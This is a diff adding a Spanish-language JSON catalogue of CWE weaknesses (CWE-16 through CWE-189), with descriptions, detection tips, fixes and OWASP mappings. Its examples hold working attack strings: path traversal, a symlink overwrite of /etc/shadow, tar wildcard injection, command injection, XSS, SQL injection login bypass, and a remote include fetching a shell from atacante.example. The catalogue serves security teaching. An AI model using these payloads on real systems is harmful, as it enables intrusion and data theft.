@@ -1,0 +1,1676 @@
+[
+  {
+    "id": "CWE-16",
+    "nombre": "Configuración (categoría)",
+    "nombre_en": "Configuration",
+    "resumen": "Categoría antigua para fallos introducidos al configurar el software, no al programarlo.",
+    "que_es": "Es una categoría amplia y antigua de MITRE que agrupa los fallos que aparecen al configurar un producto: opciones inseguras por defecto, servicios de depuración activos, cabeceras de seguridad ausentes o permisos demasiado abiertos. NVD la usó mucho en CVE anteriores a 2016, cuando todavía no se afinaba tanto la clasificación. MITRE ya no permite usarla para clasificar vulnerabilidades nuevas, así que cuando la veas tienes que leer la descripción del CVE para saber cuál es el fallo concreto. Lo que consigue un atacante depende del ajuste: desde leer información interna hasta tomar el control del servicio.",
+    "como_reconocerlo": [
+      "La descripción del CVE habla de una opción «por defecto», de un fichero de configuración o de un modo de depuración.",
+      "El arreglo del fabricante es cambiar un valor por defecto, no corregir código.",
+      "En una prueba aparecen paneles de administración, consolas de depuración o listados de directorios accesibles sin necesidad.",
+      "Escáneres como Nikto, Nuclei o testssl.sh marcan ajustes inseguros (TLS antiguo, cabeceras ausentes, métodos HTTP peligrosos)."
+    ],
+    "ejemplo": "Descripción típica en NVD (CWE-16):\n«La configuración por defecto de Producto X anterior a 2.1 habilita la consola de depuración...»\n\nComprobación en la prueba:\n$ curl -s https://victima.example/debug/console\n<title>Werkzeug Debugger</title>   # consola interactiva expuesta",
+    "como_arreglarlo": [
+      "Partir de una configuración endurecida (guías CIS o del fabricante) en lugar de la que viene por defecto.",
+      "Desactivar en producción los modos de depuración, las páginas de ejemplo y los servicios que no se usen.",
+      "Versionar la configuración y revisarla de forma automática en el despliegue (infraestructura como código, linters de configuración).",
+      "Al analizar el CVE, buscar el CWE concreto que hay debajo (por ejemplo CWE-732 o CWE-942)."
+    ],
+    "owasp": "A05:2021 – Configuración de seguridad incorrecta",
+    "relacionados": [
+      "CWE-732",
+      "CWE-942",
+      "CWE-209"
+    ]
+  },
+  {
+    "id": "CWE-19",
+    "nombre": "Errores de procesamiento de datos (categoría)",
+    "nombre_en": "Data Processing Errors",
+    "resumen": "Categoría antigua para fallos al leer, interpretar o transformar datos de entrada.",
+    "que_es": "Es una categoría amplia y antigua de MITRE que agrupa los fallos en el tratamiento de datos: analizar mal un formato, no manejar bien estructuras anidadas, confundir codificaciones o procesar XML de forma insegura. NVD la asignó a muchos CVE antiguos de parsers de imágenes, documentos, protocolos y XML. MITRE no permite usarla para vulnerabilidades nuevas, porque no dice cuál es el fallo exacto. Según el caso, el atacante puede provocar caídas, leer ficheros o llegar a ejecutar código con un fichero o mensaje manipulado.",
+    "como_reconocerlo": [
+      "El CVE afecta a un parser o a una función que lee un formato (XML, PDF, imágenes, protocolos de red).",
+      "La explotación consiste en entregar un fichero o mensaje malformado.",
+      "Con fuzzing (AFL++, libFuzzer, Radamsa) aparecen cuelgues al procesar entradas raras.",
+      "La descripción menciona «malformed», «crafted file» o «improper parsing»."
+    ],
+    "ejemplo": "Descripción típica en NVD (CWE-19):\n«Biblioteca X anterior a 1.4 no procesa correctamente las entidades de ficheros XML manipulados...»\n\nLo que hay debajo suele ser algo más concreto:\n- XXE (CWE-611) o billion laughs (CWE-776) en XML\n- Lectura fuera de límites (CWE-125) en un parser binario",
+    "como_arreglarlo": [
+      "Validar estructura, tamaño y profundidad de los datos antes de procesarlos.",
+      "Usar parsers mantenidos y con opciones seguras (por ejemplo, entidades externas desactivadas en XML).",
+      "Pasar fuzzing a los parsers propios antes de publicarlos.",
+      "Al analizar el CVE, identificar el CWE concreto (CWE-20, CWE-611, CWE-776, CWE-125...)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-20",
+      "CWE-611",
+      "CWE-776"
+    ]
+  },
+  {
+    "id": "CWE-20",
+    "nombre": "Validación de entrada incorrecta",
+    "nombre_en": "Improper Input Validation",
+    "resumen": "El programa acepta datos sin comprobar que tienen el formato, tipo o rango esperados.",
+    "que_es": "El software recibe datos (de un formulario, una API, un fichero o un paquete de red) y los usa sin verificar que son válidos: tipo, longitud, rango, formato o coherencia con la lógica de negocio. Pasa porque se confía en el cliente o porque solo se valida en el navegador. Es una debilidad muy genérica y suele ser la puerta de otras más concretas, como inyecciones, desbordamientos o fallos de lógica. Un atacante puede saltarse reglas de negocio (precios negativos, cantidades imposibles), provocar errores o encadenar con otra vulnerabilidad.",
+    "como_reconocerlo": [
+      "Enviar valores fuera de rango (negativos, cero, enormes, decimales) y ver que el servidor los acepta.",
+      "Quitar la validación del navegador (JavaScript, atributos HTML) con Burp y comprobar que el servidor no valida nada.",
+      "Cambiar el tipo de dato: un array o un objeto donde se espera un número o un texto.",
+      "En el código, parámetros que pasan directamente a cálculos, consultas o llamadas al sistema sin ningún control."
+    ],
+    "ejemplo": "# El servidor confía en la cantidad que llega del cliente\ncantidad = int(request.form['cantidad'])\ntotal = cantidad * PRECIO_UNIDAD\ncobrar(usuario, total)\n\n# Petición del atacante:\nPOST /carrito/comprar\ncantidad=-5        → total negativo: el sistema le abona dinero",
+    "como_arreglarlo": [
+      "Validar en el servidor siempre, aunque también se valide en el cliente.",
+      "Usar listas de permitidos (tipos, rangos, longitudes, formatos con regex ancladas) en vez de listas de prohibidos.",
+      "Validar con esquemas (JSON Schema, Pydantic, Joi) en la frontera de la aplicación.",
+      "Rechazar la petición entera ante un valor inválido, en lugar de intentar «arreglarlo»."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-74",
+      "CWE-89",
+      "CWE-190",
+      "CWE-79"
+    ]
+  },
+  {
+    "id": "CWE-22",
+    "nombre": "Path traversal (recorrido de directorios)",
+    "nombre_en": "Improper Limitation of a Pathname to a Restricted Directory",
+    "resumen": "El usuario controla una ruta de fichero y puede salir del directorio permitido con secuencias como ../.",
+    "que_es": "La aplicación construye una ruta de fichero con datos del usuario para leer, escribir o borrar, pero no comprueba que el resultado se quede dentro del directorio previsto. Con secuencias como ../ o con rutas absolutas el atacante sube niveles y llega a cualquier fichero que pueda leer el proceso. Pasa por concatenar rutas sin normalizarlas ni validar el resultado. Permite leer ficheros sensibles (/etc/passwd, claves, configuración con contraseñas, código fuente) y, si la operación es de escritura, sobrescribir ficheros y llegar a ejecutar código.",
+    "como_reconocerlo": [
+      "Parámetros que parecen nombres de fichero: ?file=, ?doc=, ?template=, ?lang=, ?path=.",
+      "Probar ../../../../etc/passwd o ..\\..\\..\\windows\\win.ini, también codificado (%2e%2e%2f, ..%252f) o con variantes como ....//.",
+      "Probar rutas absolutas directamente (/etc/passwd), porque algunas funciones descartan la base si la ruta es absoluta.",
+      "En el código, open(), readFile() o include con un trozo de ruta que viene de la petición."
+    ],
+    "ejemplo": "GET /descargar?archivo=../../../../etc/passwd\n\n# Python vulnerable\nruta = os.path.join('/var/www/ficheros', request.args['archivo'])\nreturn open(ruta).read()\n\n# Ojo: os.path.join descarta la base si el segundo trozo es absoluto\nGET /descargar?archivo=/etc/passwd",
+    "como_arreglarlo": [
+      "No usar el nombre que manda el usuario: usar un identificador y buscar el fichero real en una tabla.",
+      "Si hace falta usar la ruta, normalizarla (realpath, Path.resolve) y comprobar que sigue dentro del directorio base.",
+      "Aceptar solo nombres con una lista de caracteres permitidos (sin barras ni puntos dobles).",
+      "Ejecutar el servicio con los permisos mínimos o en un contenedor para limitar lo que se puede leer."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-59",
+      "CWE-98",
+      "CWE-20",
+      "CWE-434"
+    ]
+  },
+  {
+    "id": "CWE-59",
+    "nombre": "Seguimiento de enlaces (link following)",
+    "nombre_en": "Improper Link Resolution Before File Access",
+    "resumen": "El programa abre un fichero sin comprobar que la ruta es un enlace simbólico o un junction que apunta a otro sitio.",
+    "que_es": "Un proceso con privilegios trabaja con un fichero en una ruta que un usuario sin privilegios puede controlar, por ejemplo en /tmp o en una carpeta compartida. El atacante sustituye ese fichero por un enlace simbólico (o, en Windows, un junction o enlace duro) que apunta a un fichero protegido, y el proceso privilegiado lo lee, lo sobrescribe o le cambia los permisos. Es una fuente clásica de escaladas de privilegios locales, tanto en Linux como en servicios de Windows y antivirus. Suele combinarse con una condición de carrera entre la comprobación y el uso del fichero.",
+    "como_reconocerlo": [
+      "Servicios o scripts que corren como root/SYSTEM y escriben en rutas predecibles dentro de directorios escribibles por todos.",
+      "Operaciones como chmod, chown, copia o borrado sobre rutas que el usuario puede crear antes que el servicio.",
+      "Con Process Monitor (Windows) o strace (Linux), ver accesos privilegiados a rutas de carpetas como C:\\ProgramData o /tmp.",
+      "En el código, open() sin O_NOFOLLOW ni O_EXCL, o comprobaciones con stat() en lugar de lstat()."
+    ],
+    "ejemplo": "# Script que corre como root cada noche\necho \"$DATOS\" > /tmp/app.log\n\n# El atacante, antes de que se ejecute:\n$ ln -s /etc/shadow /tmp/app.log\n# root escribe en /etc/shadow y lo corrompe\n\n# En Linux moderno fs.protected_symlinks=1 bloquea este caso concreto en /tmp,\n# pero no en directorios sin sticky bit ni en carpetas del propio atacante.",
+    "como_arreglarlo": [
+      "Crear ficheros temporales con funciones seguras (mkstemp, tempfile) en directorios privados.",
+      "Abrir con O_NOFOLLOW y O_EXCL, y trabajar sobre el descriptor ya abierto (fchmod, fchown) en lugar de volver a usar la ruta.",
+      "No hacer operaciones privilegiadas en rutas escribibles por usuarios sin privilegios.",
+      "Mantener activadas las protecciones del sistema (fs.protected_symlinks, fs.protected_hardlinks)."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-362",
+      "CWE-22",
+      "CWE-732",
+      "CWE-269"
+    ]
+  },
+  {
+    "id": "CWE-74",
+    "nombre": "Inyección (genérica)",
+    "nombre_en": "Improper Neutralization of Special Elements in Output Used by a Downstream Component",
+    "resumen": "Datos del usuario llegan a otro intérprete o componente sin neutralizar y cambian el significado de lo que este ejecuta.",
+    "que_es": "Es la debilidad general de la que cuelgan casi todas las inyecciones: SQL, comandos, XSS, LDAP, plantillas, cabeceras. La aplicación construye un mensaje para otro componente (una consulta, un comando, un documento HTML, un filtro LDAP) mezclando datos del usuario con la sintaxis de ese componente. Si los datos contienen caracteres especiales de esa sintaxis, dejan de ser datos y pasan a ser instrucciones. El atacante consigue lo que permita el intérprete: leer o modificar datos, ejecutar comandos o código en el navegador de otro usuario.",
+    "como_reconocerlo": [
+      "Meter caracteres especiales del intérprete de destino (' \" ; | ( ) * < > { }) y observar errores o cambios de comportamiento.",
+      "Buscar en el código concatenaciones o f-strings que construyen consultas, comandos o filtros.",
+      "Probar comodines (* en LDAP, % en LIKE) para ver si devuelven más resultados de los debidos.",
+      "Si la debilidad concreta es clara, el CVE suele llevar además un CWE hijo (79, 89, 78, 90, 1336...)."
+    ],
+    "ejemplo": "# Filtro LDAP construido con concatenación\nfiltro = '(cn=' + nombre + ')'\nconexion.search('dc=empresa,dc=local', filtro)\n\n# Entrada del atacante:\nnombre = *\n# Filtro resultante: (cn=*)  → devuelve todos los usuarios del directorio",
+    "como_arreglarlo": [
+      "Separar código y datos con APIs parametrizadas (consultas preparadas, listas de argumentos, plantillas con autoescapado).",
+      "Si no hay API segura, escapar con la función específica del intérprete de destino (por ejemplo, escape de filtros LDAP según RFC 4515).",
+      "Validar la entrada con listas de permitidos antes de usarla.",
+      "Dar al componente de destino los permisos mínimos para limitar el daño."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-89",
+      "CWE-78",
+      "CWE-79",
+      "CWE-1336"
+    ]
+  },
+  {
+    "id": "CWE-77",
+    "nombre": "Inyección de comandos",
+    "nombre_en": "Improper Neutralization of Special Elements used in a Command",
+    "resumen": "La aplicación arma un comando con datos del usuario y estos pueden añadir comandos u opciones que no estaban previstos.",
+    "que_es": "La aplicación construye un comando para otro programa o intérprete (una shell, una utilidad del sistema, un intérprete propio) usando datos externos. Si esos datos no se neutralizan, el atacante puede encadenar comandos nuevos o inyectar opciones del programa que cambian por completo lo que hace. Es la versión general de la inyección de comandos del sistema operativo (CWE-78) e incluye la inyección de argumentos. El resultado habitual es la ejecución de comandos con los permisos del proceso.",
+    "como_reconocerlo": [
+      "Funcionalidades que llaman a herramientas externas: conversores, backups, ping, compresores, git, ImageMagick.",
+      "Probar separadores (; | & && || salto de línea) y también valores que empiecen por - o -- para inyectar opciones.",
+      "En el código, llamadas a system(), exec(), popen(), subprocess con shell=True o argumentos que aceptan comodines.",
+      "Comandos ejecutados sobre ficheros cuyo nombre controla el usuario."
+    ],
+    "ejemplo": "# Cron que hace copia de un directorio escribible por usuarios:\ncd /srv/subidas && tar czf /backup/copia.tgz *\n\n# El atacante crea ficheros cuyo nombre es una opción de tar:\n$ touch -- '--checkpoint=1'\n$ touch -- '--checkpoint-action=exec=sh shell.sh'\n# Al expandirse el *, tar recibe esas opciones y ejecuta shell.sh",
+    "como_arreglarlo": [
+      "Evitar la shell: pasar el comando como lista de argumentos (subprocess.run([...]) sin shell=True).",
+      "Poner -- antes de los argumentos que vienen del usuario y usar rutas con ./ al expandir comodines.",
+      "Validar la entrada con listas de permitidos estrictas (por ejemplo, solo IP o nombres alfanuméricos).",
+      "Cuando exista, usar una biblioteca nativa en lugar de llamar a una herramienta externa."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-78",
+      "CWE-74",
+      "CWE-94",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-78",
+    "nombre": "Inyección de comandos del sistema operativo",
+    "nombre_en": "Improper Neutralization of Special Elements used in an OS Command",
+    "resumen": "Datos del usuario acaban dentro de un comando de shell y permiten ejecutar comandos arbitrarios en el servidor.",
+    "que_es": "La aplicación ejecuta un comando del sistema operativo concatenando datos que vienen del usuario. La shell interpreta metacaracteres como ; | & $() o los saltos de línea, así que el atacante puede cerrar el comando legítimo y añadir el suyo. Es muy frecuente en paneles web de routers, cámaras, NAS y herramientas de diagnóstico (ping, traceroute, nslookup). Normalmente da ejecución remota de comandos con el usuario del servicio, que en dispositivos embebidos muchas veces es root.",
+    "como_reconocerlo": [
+      "Formularios de diagnóstico de red o utilidades que claramente llaman a un comando por debajo.",
+      "Probar payloads como ;id, |id, $(id), `id`, %0aid y, si no hay salida, retardos con ;sleep 10 o peticiones DNS hacia un dominio propio (Burp Collaborator, interactsh).",
+      "En el código, system(), exec(), shell_exec(), popen(), Runtime.exec() con cadenas concatenadas, o subprocess con shell=True.",
+      "Mensajes de error de la shell en la respuesta (sh: 1: ...: not found)."
+    ],
+    "ejemplo": "<?php\n// Herramienta de ping del panel\nsystem('ping -c 1 ' . $_GET['host']);\n?>\n\nGET /ping.php?host=127.0.0.1;id\n→ uid=33(www-data) gid=33(www-data) groups=33(www-data)\n\nVariantes: 127.0.0.1|id   127.0.0.1$(id)   127.0.0.1%0aid",
+    "como_arreglarlo": [
+      "No usar la shell: llamar al programa con una lista de argumentos (execve, subprocess.run([...]), ProcessBuilder).",
+      "Validar con listas de permitidos estrictas (por ejemplo, que sea una IP válida con ipaddress.ip_address).",
+      "Si es inevitable pasar por la shell, escapar cada argumento (shlex.quote, escapeshellarg).",
+      "Ejecutar el servicio con un usuario sin privilegios y, en dispositivos, sin root."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-77",
+      "CWE-74",
+      "CWE-94",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-79",
+    "nombre": "Cross-site scripting (XSS)",
+    "nombre_en": "Improper Neutralization of Input During Web Page Generation",
+    "resumen": "La web inserta datos del usuario en la página sin escaparlos y un atacante puede ejecutar JavaScript en el navegador de otros.",
+    "que_es": "La aplicación mete en el HTML datos controlados por el usuario (parámetros, comentarios, nombres de perfil) sin codificarlos para el contexto donde van. El navegador los interpreta como código y ejecuta el JavaScript del atacante con el origen de la web vulnerable. Puede ser reflejado (viene en la petición), almacenado (queda guardado y afecta a todos los que vean la página) o basado en DOM (lo genera el propio JavaScript de la página). Con él se roban sesiones si las cookies no son HttpOnly, se hacen acciones en nombre de la víctima, se leen datos de la página o se muestran formularios falsos.",
+    "como_reconocerlo": [
+      "Meter una cadena única (por ejemplo xss123'\"<>) y buscar dónde y cómo aparece en la respuesta.",
+      "Probar payloads según el contexto: <script>alert(1)</script>, \"><img src=x onerror=alert(1)>, javascript:alert(1) en enlaces, '-alert(1)-' dentro de JavaScript.",
+      "En código JavaScript, sinks peligrosos como innerHTML, document.write, eval o el uso de location.hash sin limpiar.",
+      "En plantillas, salidas sin escapar: |safe, {!! !!}, dangerouslySetInnerHTML, v-html, <%- %>."
+    ],
+    "ejemplo": "<!-- PHP vulnerable -->\n<p>Hola, <?php echo $_GET['nombre']; ?></p>\n\nGET /saludo.php?nombre=<script>alert(document.domain)</script>\n\nSi el valor va dentro de un atributo:\n<input value=\"<?php echo $_GET['q']; ?>\">\nq=\"><img src=x onerror=alert(1)>",
+    "como_arreglarlo": [
+      "Codificar la salida según el contexto (HTML, atributo, JavaScript, URL) con las funciones del framework.",
+      "Usar plantillas con autoescapado activo y evitar las salidas «raw» o «safe».",
+      "Si hay que permitir HTML, limpiarlo con una biblioteca mantenida como DOMPurify.",
+      "Añadir una Content-Security-Policy restrictiva y marcar las cookies de sesión como HttpOnly."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-74",
+      "CWE-1336",
+      "CWE-352",
+      "CWE-1021"
+    ]
+  },
+  {
+    "id": "CWE-89",
+    "nombre": "Inyección SQL",
+    "nombre_en": "Improper Neutralization of Special Elements used in an SQL Command",
+    "resumen": "Datos del usuario se concatenan en una consulta SQL y permiten cambiar lo que la base de datos ejecuta.",
+    "que_es": "La aplicación construye consultas SQL pegando texto que viene del usuario. Si ese texto contiene comillas, comentarios u operadores SQL, el atacante modifica la lógica de la consulta. Pasa por no usar consultas parametrizadas, a veces también en ORM cuando se usan consultas en crudo. Permite saltarse el login, extraer la base de datos entera (con UNION, errores o técnicas a ciegas), modificar datos y, según el motor y los permisos, leer ficheros o ejecutar comandos.",
+    "como_reconocerlo": [
+      "Meter una comilla simple o doble y ver errores de SQL o cambios en la respuesta.",
+      "Comparar respuestas con condiciones verdaderas y falsas (' AND 1=1-- - frente a ' AND 1=2-- -) o con retardos (' AND SLEEP(5)-- -).",
+      "Revisar también parámetros menos obvios: ORDER BY, cabeceras, cookies, JSON y campos de búsqueda.",
+      "En el código, consultas construidas con +, f-strings, format() o interpolación, aunque estén dentro de un ORM.",
+      "Confirmar con sqlmap solo cuando esté permitido por el alcance de la prueba."
+    ],
+    "ejemplo": "$q = \"SELECT * FROM usuarios WHERE user = '\" . $_POST['user'] .\n     \"' AND pass = '\" . $_POST['pass'] . \"'\";\n\nPayload en el campo user:  admin'-- -\nConsulta resultante:\nSELECT * FROM usuarios WHERE user = 'admin'-- -' AND pass = '...'\n→ entra como admin sin saber la contraseña\n\nExtracción con UNION:\n' UNION SELECT username, password FROM usuarios-- -",
+    "como_arreglarlo": [
+      "Usar siempre consultas parametrizadas (prepared statements) o el ORM sin SQL en crudo.",
+      "Para nombres de columnas u orden (ORDER BY), que no se pueden parametrizar, usar una lista de valores permitidos.",
+      "Conectar a la base de datos con un usuario con los permisos mínimos.",
+      "No mostrar errores de SQL al usuario."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-74",
+      "CWE-20",
+      "CWE-209"
+    ]
+  },
+  {
+    "id": "CWE-94",
+    "nombre": "Inyección de código",
+    "nombre_en": "Improper Control of Generation of Code",
+    "resumen": "La aplicación evalúa como código datos que controla el usuario, lo que permite ejecutar código arbitrario.",
+    "que_es": "La aplicación genera o evalúa código del propio lenguaje (Python, PHP, JavaScript, Ruby...) usando datos externos, por ejemplo con eval(), exec(), Function() o assert() en PHP antiguo. El atacante no inyecta en otro intérprete, sino en el mismo en el que corre la aplicación, así que puede usar todo el lenguaje. Aparece en calculadoras, filtros dinámicos, plugins o configuraciones que se interpretan como código. El resultado suele ser ejecución remota de código con los permisos del proceso.",
+    "como_reconocerlo": [
+      "Funcionalidades que aceptan expresiones, fórmulas o fragmentos de código.",
+      "Probar operaciones que delaten la evaluación (7*7, '7'*7, sleep, constructores del lenguaje) y ver si el resultado cambia.",
+      "En el código, eval, exec, compile, Function(), setTimeout con cadenas, create_function o preg_replace con /e.",
+      "Mensajes de error del intérprete (SyntaxError, Parse error) al enviar caracteres sueltos."
+    ],
+    "ejemplo": "# Calculadora en Flask\n@app.route('/calcular')\ndef calcular():\n    return str(eval(request.args['expr']))\n\nGET /calcular?expr=2*21                                  → 42\nGET /calcular?expr=__import__('os').popen('id').read()   → uid=1000(app) ...",
+    "como_arreglarlo": [
+      "No evaluar código construido con datos del usuario; usar un parser específico (por ejemplo, ast.literal_eval o una biblioteca de expresiones matemáticas).",
+      "Si se necesita lógica configurable, ofrecer un lenguaje limitado (reglas, JSON) en lugar de código real.",
+      "Validar la entrada con listas de permitidos muy estrictas.",
+      "Ejecutar el proceso con privilegios mínimos y aislado."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-74",
+      "CWE-78",
+      "CWE-1336",
+      "CWE-502"
+    ]
+  },
+  {
+    "id": "CWE-98",
+    "nombre": "Inclusión de ficheros en PHP (RFI/LFI)",
+    "nombre_en": "Improper Control of Filename for Include/Require Statement in PHP Program",
+    "resumen": "Un include o require de PHP usa un nombre de fichero que controla el usuario, lo que permite cargar código ajeno o leer ficheros.",
+    "que_es": "La aplicación PHP decide qué fichero incluir a partir de un parámetro, típicamente para cargar «páginas» o idiomas. Si no se restringe, el atacante puede incluir ficheros locales (LFI) para leerlos o ejecutarlos, o ficheros remotos (RFI) si allow_url_include está activado. Con LFI se suele llegar a ejecución de código usando wrappers de PHP, ficheros subidos o logs envenenados. Es un clásico de CTF y de aplicaciones PHP antiguas.",
+    "como_reconocerlo": [
+      "Parámetros como ?page=, ?lang=, ?module=, ?view= que cambian el contenido cargado.",
+      "Probar ../../../../etc/passwd y wrappers como php://filter/convert.base64-encode/resource=index.",
+      "Si allow_url_include está activo, probar una URL propia (?page=http://atacante.example/shell).",
+      "En el código, include, require, include_once o require_once con variables que vienen de $_GET, $_POST o $_COOKIE."
+    ],
+    "ejemplo": "<?php include($_GET['pagina'] . '.php'); ?>\n\nLFI leyendo código fuente (sin ejecutarlo):\n?pagina=php://filter/convert.base64-encode/resource=config\n\nRFI (si allow_url_include=On):\n?pagina=http://atacante.example/shell     → incluye shell.php remoto",
+    "como_arreglarlo": [
+      "No construir rutas de include con datos del usuario: usar un mapa fijo de valores permitidos a ficheros.",
+      "Desactivar allow_url_include (y allow_url_fopen si no se necesita).",
+      "Limitar los directorios accesibles con open_basedir.",
+      "Guardar los ficheros subidos fuera de las rutas incluibles y sin extensión ejecutable."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-22",
+      "CWE-94",
+      "CWE-434"
+    ]
+  },
+  {
+    "id": "CWE-113",
+    "nombre": "Inyección CRLF en cabeceras HTTP",
+    "nombre_en": "Improper Neutralization of CRLF Sequences in HTTP Headers",
+    "resumen": "Datos del usuario con saltos de línea (CR LF) se meten en cabeceras HTTP y permiten añadir cabeceras o partir la respuesta.",
+    "que_es": "La aplicación pone datos del usuario en una cabecera de respuesta (Location, Set-Cookie, cabeceras propias) sin eliminar los caracteres \\r\\n. Como HTTP separa las cabeceras con CRLF, el atacante puede añadir cabeceras nuevas o incluso un cuerpo entero (HTTP response splitting). Los frameworks modernos suelen rechazar estos caracteres, así que aparece sobre todo en servidores propios, proxies y dispositivos embebidos. Permite fijar cookies en la víctima, envenenar cachés o provocar XSS.",
+    "como_reconocerlo": [
+      "Parámetros que se reflejan en cabeceras: redirecciones, idioma, nombres de fichero en Content-Disposition.",
+      "Probar %0d%0a y variantes (%0a sola, %E5%98%8A%E5%98%8D en algunos parsers Unicode) seguidas de una cabecera inventada.",
+      "Ver en la respuesta cruda (Burp) si aparece la cabecera inyectada como línea independiente.",
+      "En el código, escritura manual de cabeceras con concatenación o servidores HTTP hechos a mano."
+    ],
+    "ejemplo": "GET /idioma?lang=es%0d%0aSet-Cookie:%20sesion=atacante HTTP/1.1\n\nRespuesta del servidor vulnerable:\nHTTP/1.1 302 Found\nLocation: /inicio?lang=es\nSet-Cookie: sesion=atacante",
+    "como_arreglarlo": [
+      "Usar las APIs del framework para poner cabeceras, que rechazan CR y LF.",
+      "Eliminar o rechazar \\r y \\n (y sus codificaciones) en cualquier valor que vaya a una cabecera.",
+      "Codificar los valores de URL en redirecciones (urlencode) en lugar de pegarlos tal cual.",
+      "Mantener actualizados servidores y proxies para que normalicen las cabeceras."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-74",
+      "CWE-444",
+      "CWE-601",
+      "CWE-79"
+    ]
+  },
+  {
+    "id": "CWE-119",
+    "nombre": "Desbordamiento de búfer (acceso fuera de los límites de memoria)",
+    "nombre_en": "Improper Restriction of Operations within the Bounds of a Memory Buffer",
+    "resumen": "El programa lee o escribe fuera del espacio de memoria reservado para un búfer.",
+    "que_es": "Es la debilidad general de los fallos de memoria en lenguajes como C y C++: el programa opera sobre un búfer sin comprobar que los índices o longitudes caben en él. Pasa por copiar datos con funciones sin límite, calcular mal tamaños o fiarse de longitudes que manda el atacante. Las variantes concretas son la escritura fuera de límites (CWE-787) y la lectura fuera de límites (CWE-125). Según el caso, el atacante provoca caídas, filtra memoria (claves, punteros) o ejecuta código. NVD la asignó durante años a muchísimos CVE de desbordamientos.",
+    "como_reconocerlo": [
+      "Funciones peligrosas en el código: strcpy, strcat, sprintf, gets, memcpy con longitudes que vienen de la entrada.",
+      "Fuzzing con AddressSanitizer: informes de heap-buffer-overflow o stack-buffer-overflow.",
+      "Entradas largas o con campos de longitud manipulados que hacen caer el programa (segfault).",
+      "En CTF de exploiting, binarios sin canario o sin PIE que leen entrada con gets o read sin límite."
+    ],
+    "ejemplo": "void copiar(const char *entrada) {\n    char buf[64];\n    memcpy(buf, entrada, strlen(entrada) + 1);   // sin comprobar que cabe en 64 bytes\n}\n\n$ ./programa $(python3 -c 'print(\"A\"*200)')\nSegmentation fault   # se ha pisado la dirección de retorno",
+    "como_arreglarlo": [
+      "Comprobar siempre el tamaño de destino antes de copiar y usar funciones con límite (snprintf, strlcpy, memcpy con tamaños validados).",
+      "Usar lenguajes o tipos seguros en memoria (Rust, std::vector o std::string con .at()) cuando sea posible.",
+      "Compilar con protecciones: canarios de pila, FORTIFY_SOURCE, PIE, ASLR, NX, CFI.",
+      "Pasar fuzzing con sanitizers (ASan, UBSan) en las pruebas."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-787",
+      "CWE-125",
+      "CWE-190",
+      "CWE-416"
+    ]
+  },
+  {
+    "id": "CWE-125",
+    "nombre": "Lectura fuera de límites",
+    "nombre_en": "Out-of-bounds Read",
+    "resumen": "El programa lee memoria antes del inicio o después del final de un búfer.",
+    "que_es": "El programa accede a un búfer con un índice o una longitud que se sale de su tamaño real y lee memoria contigua. Suele pasar al fiarse de un campo de longitud que manda el atacante o al no comprobar índices negativos. La memoria leída puede contener datos de otros usuarios, claves o punteros, y eso último sirve para saltarse ASLR antes de explotar otro fallo. Heartbleed (OpenSSL) es el ejemplo más conocido. También puede provocar caídas si se lee una dirección no mapeada.",
+    "como_reconocerlo": [
+      "Protocolos o formatos con campos de longitud que el programa usa para copiar o responder.",
+      "Respuestas más largas de lo esperado o con basura binaria al manipular longitudes.",
+      "Informes de AddressSanitizer de tipo heap-buffer-overflow READ durante fuzzing.",
+      "En el código, accesos tabla[i] sin comprobar 0 <= i < tamaño, o memcpy con una longitud declarada por el cliente."
+    ],
+    "ejemplo": "// El cliente dice cuánto ocupan sus datos y el servidor se lo cree\nstruct latido { uint16_t longitud; char datos[]; };\n\nvoid responder(struct latido *p, size_t recibido) {\n    // falta: if (p->longitud > recibido - sizeof(*p)) return;\n    memcpy(respuesta, p->datos, p->longitud);   // lee hasta 64 KB de memoria ajena\n    enviar(respuesta, p->longitud);\n}",
+    "como_arreglarlo": [
+      "Validar cada longitud e índice frente al tamaño real de los datos recibidos.",
+      "Usar índices sin signo o comprobar explícitamente los negativos.",
+      "Usar contenedores con comprobación de límites o lenguajes seguros en memoria.",
+      "Pasar fuzzing con ASan sobre los parsers."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-119",
+      "CWE-787",
+      "CWE-190",
+      "CWE-200"
+    ]
+  },
+  {
+    "id": "CWE-189",
+    "nombre": "Errores numéricos (categoría)",
+    "nombre_en": "Numeric Errors",
+    "resumen": "Categoría antigua para fallos al calcular, convertir o comparar números.",
+    "que_es": "Es una categoría amplia y antigua de MITRE que agrupa los fallos con números: desbordamientos de enteros, conversiones entre tipos con y sin signo, truncamientos, divisiones por cero y errores de redondeo. NVD la asignó a muchos CVE antiguos, sobre todo en código C y C++. MITRE no permite usarla para clasificar vulnerabilidades nuevas, así que hay que mirar la descripción para saber qué pasa exactamente. Lo habitual es que el error numérico lleve a reservar poca memoria y acabe en un desbordamiento de búfer, o a saltarse una comprobación de límites.",
+    "como_reconocerlo": [
+      "La descripción del CVE habla de «integer overflow», «signedness», «truncation» o «divide by zero».",
+      "El parche añade comprobaciones antes de multiplicar o sumar tamaños, o cambia tipos (int a size_t).",
+      "Al probar, valores límite (0, -1, 2147483647, 4294967295) provocan comportamientos raros o caídas.",
+      "Fuzzing con UndefinedBehaviorSanitizer muestra avisos de desbordamiento."
+    ],
